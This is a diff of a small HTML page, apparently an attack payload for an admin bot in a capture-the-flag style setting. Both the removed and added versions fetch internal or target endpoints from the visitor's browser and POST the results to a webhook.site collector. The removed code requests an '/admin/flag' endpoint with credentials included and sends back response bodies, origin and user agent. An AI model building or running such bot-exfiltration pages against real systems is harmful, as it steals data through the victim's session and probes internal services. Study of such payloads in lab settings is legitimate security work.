@@ -1,83 +1,47 @@
 
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
   <meta charset="UTF-8">
   <title>Bot Test</title>
 </head>
 <body>
-  <h2>IronVault Diagnostic</h2>
-  <pre id="result">Starting...</pre>
+<script>
+  const WEBHOOK =
+    "https://webhook.site/a01b82f3-839b-479e-96db-6655157935bb";
 
-  <script>
-    const WEBHOOK =
-      "https://webhook.site/a01b82f3-839b-479e-96db-6655157935bb";
+  const TARGET = "http://3.111.13.29:34719";
 
-    const results = [];
+  async function report(message) {
+    try {
+      await fetch(WEBHOOK, {
+        method: "POST",
+        mode: "no-cors",
+        body: message
+      });
+    } catch (e) {}
+  }
 
-    function log(message) {
-      results.push(
-        new Date().toISOString() + " " + message
-      );
-      document.getElementById("result").textContent =
-        results.join("\n");
-    }
-
-    async function report() {
-      try {
-        await fetch(WEBHOOK, {
-          method: "POST",
-          mode: "no-cors",
-          body: results.join("\n")
-        });
-      } catch (e) {
-        console.error("Webhook error:", e);
-      }
-    }
-
-    async function testRequest(url) {
-      log("REQUEST: " + url);
-
-      try {
-        const response = await fetch(url, {
-          credentials: "include",
-          cache: "no-store"
-        });
-
-        log("STATUS: " + response.status);
-        log("TYPE: " + response.type);
-        log("URL: " + response.url);
-
-        const body = await response.text();
-
-        log("BODY LENGTH: " + body.length);
-        log("BODY PREVIEW: " + body.slice(0, 500));
-      } catch (e) {
-        log("ERROR: " + e.name + " | " + e.message);
-      }
-
-      await report();
-    }
-
-    async function run() {
-      log("BOT JAVASCRIPT EXECUTED");
-      log("ORIGIN: " + location.origin);
-      log("USER AGENT: " + navigator.userAgent);
-
-      await testRequest(
-        "http://vault.test:8890/healthz"
+  async function run() {
+    try {
+      const response = await fetch(
+        TARGET + "/healthz",
+        { mode: "cors" }
       );
 
-      await testRequest(
-        "http://vault.test:8890/admin/flag?prefix="
+      await report(
+        "STATUS: " + response.status
       );
-
-      await report();
-
-      document.title = "DONE";
+    } catch (e) {
+      await report(
+        "ERROR: " + e.name + " | " + e.message
+      );
     }
 
-    run();
-  </script>
+    document.title = "DONE";
+  }
+
+  run();
+</script>
 </body>
 </html>
